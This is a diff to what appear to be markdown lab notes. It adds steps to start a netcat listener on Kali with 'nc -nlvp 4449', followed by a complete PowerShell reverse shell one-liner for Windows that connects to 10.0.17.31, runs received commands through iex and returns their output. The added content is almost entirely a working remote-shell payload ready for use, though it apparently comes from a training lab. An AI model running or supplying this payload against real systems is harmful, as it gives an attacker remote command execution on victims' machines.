@@ -140,7 +140,16 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient(â€˜10.0.17.31â€
 
 <img width="863" height="625" alt="image" src="https://github.com/user-attachments/assets/9025d3a2-7903-402b-a1b3-595a0f056faf" />
 
+* start a listening session on 4449 on kali
+
+```
+nc -nlvp 4449
+```
+* then on windows do:
 
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.31',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
+
+
+<img width="1065" height="566" alt="image" src="https://github.com/user-attachments/assets/95e3f779-50e0-48f7-916f-8d1c208ba437" />
